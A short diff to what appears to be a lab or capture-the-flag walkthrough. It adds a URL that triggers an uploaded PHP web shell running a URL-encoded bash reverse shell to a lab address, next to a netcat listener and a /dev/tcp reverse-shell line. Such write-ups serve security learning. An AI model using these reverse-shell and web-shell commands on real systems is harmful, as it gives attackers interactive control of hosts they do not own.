@@ -72,6 +72,7 @@ ncat -lvnp 4444
 Triggered from browser:
 
 bash -c 'bash -i >& /dev/tcp/<attacker_ip>/4444 0>&1'
+http://10.10.160.73/files/shell2.php?cmd=bash%20-c%20%27bash%20-i%20%3E%26%20/dev/tcp/10.10.160.68/4444%200%3E%261%27
 
 This provided interactive shell access.
 
